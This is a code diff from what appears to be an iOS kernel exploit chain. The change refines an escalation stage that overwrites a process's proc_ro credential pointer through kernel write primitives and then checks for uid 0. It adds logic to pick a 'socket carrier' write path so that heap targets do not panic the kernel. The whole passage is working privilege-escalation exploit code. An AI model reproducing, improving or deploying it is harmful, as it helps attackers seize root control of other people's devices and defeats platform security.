@@ -1704,31 +1704,55 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     krw_kread_bulk_session_end();
 
     // B3: Escalation — write target's proc_ro to our proc+0x18
+    // proc+0x18 is a HEAP address. On H18, ANE write (exact-type9) panics
+    // the kernel when targeting heap. Only the socket carrier can write heap.
     BOOL escalated = NO;
     int writeStatus = KRWStatusInvalidArgument;
+    BOOL socketActive = krw_is_socket_carrier_active();
+    BOOL heapTarget = p && ((p + 0x18) >> 32) != (scratch >> 32);
+    [self append:[NSString stringWithFormat:
+        @"B3 PLAN proc=%#llx heapTarget=%d socketActive=%d",
+        p, heapTarget ? 1 : 0, socketActive ? 1 : 0]];
     if ([self chainLooksLikeKernelPointer:targetProcRo] &&
         [self chainLooksLikeKernelPointer:myProcRo] && p) {
-        fprintf(stderr, "INTEGRAL B3: WRITE proc+0x18 (%llx): %llx -> %llx\n",
-            (unsigned long long)(p + 0x18),
-            (unsigned long long)myProcRo, (unsigned long long)targetProcRo);
-        [self append:[NSString stringWithFormat:
-            @"B3 REDIRECT proc=%#llx +0x18: %#llx -> %#llx route=exact-type9",
-            p, myProcRo, targetProcRo]];
-        writeStatus = krw_kwrite64_exact(p + 0x18, targetProcRo);
-        fprintf(stderr, "INTEGRAL B3: write status=%d\n", writeStatus);
-        [self append:[NSString stringWithFormat:
-            @"B3 REDIRECT status=%d error=%@", writeStatus,
-            writeStatus == KRWStatusOK ? @"none" : krw_last_error()]];
+        if (heapTarget && !socketActive) {
+            [self append:[NSString stringWithFormat:
+                @"B3 BLOCKED proc+0x18=%#llx is HEAP, socket carrier INACTIVE — "
+                @"ANE write would panic. Need socket carrier for heap writes.",
+                p + 0x18]];
+            [self append:[NSString stringWithFormat:
+                @"B3 DIAG myProcRo=%#llx targetProcRo=%#llx scratchBase=%#llx",
+                myProcRo, targetProcRo, scratch]];
+        } else {
+            fprintf(stderr, "INTEGRAL B3: WRITE proc+0x18 (%llx): %llx -> %llx route=%s\n",
+                (unsigned long long)(p + 0x18),
+                (unsigned long long)myProcRo, (unsigned long long)targetProcRo,
+                socketActive ? "socket" : "exact-type9");
+            [self append:[NSString stringWithFormat:
+                @"B3 REDIRECT proc=%#llx +0x18: %#llx -> %#llx route=%@",
+                p, myProcRo, targetProcRo,
+                socketActive ? @"socket" : @"exact-type9"]];
+            if (socketActive) {
+                writeStatus = krw_kwritebuf(p + 0x18, &targetProcRo,
+                                            sizeof(targetProcRo));
+            } else {
+                writeStatus = krw_kwrite64_exact(p + 0x18, targetProcRo);
+            }
+            fprintf(stderr, "INTEGRAL B3: write status=%d\n", writeStatus);
+            [self append:[NSString stringWithFormat:
+                @"B3 REDIRECT status=%d error=%@", writeStatus,
+                writeStatus == KRWStatusOK ? @"none" : krw_last_error()]];
 
-        uint32_t newUID = (uint32_t)getuid();
-        uint32_t newEUID = (uint32_t)geteuid();
-        uint32_t newGID = (uint32_t)getgid();
-        escalated = (newUID == 0);
-        fprintf(stderr, "INTEGRAL B3: RESULT uid=%u euid=%u gid=%u root=%d\n",
-            newUID, newEUID, newGID, escalated ? 1 : 0);
-        [self append:[NSString stringWithFormat:
-            @"B3 uid=%u euid=%u gid=%u ROOT=%d", newUID, newEUID, newGID,
-            escalated ? 1 : 0]];
+            uint32_t newUID = (uint32_t)getuid();
+            uint32_t newEUID = (uint32_t)geteuid();
+            uint32_t newGID = (uint32_t)getgid();
+            escalated = (newUID == 0);
+            fprintf(stderr, "INTEGRAL B3: RESULT uid=%u euid=%u gid=%u root=%d\n",
+                newUID, newEUID, newGID, escalated ? 1 : 0);
+            [self append:[NSString stringWithFormat:
+                @"B3 uid=%u euid=%u gid=%u ROOT=%d", newUID, newEUID, newGID,
+                escalated ? 1 : 0]];
+        }
     } else {
         fprintf(stderr, "INTEGRAL B3: SKIP no valid target or proc\n");
         [self append:@"B3 SKIP no valid target or proc"];
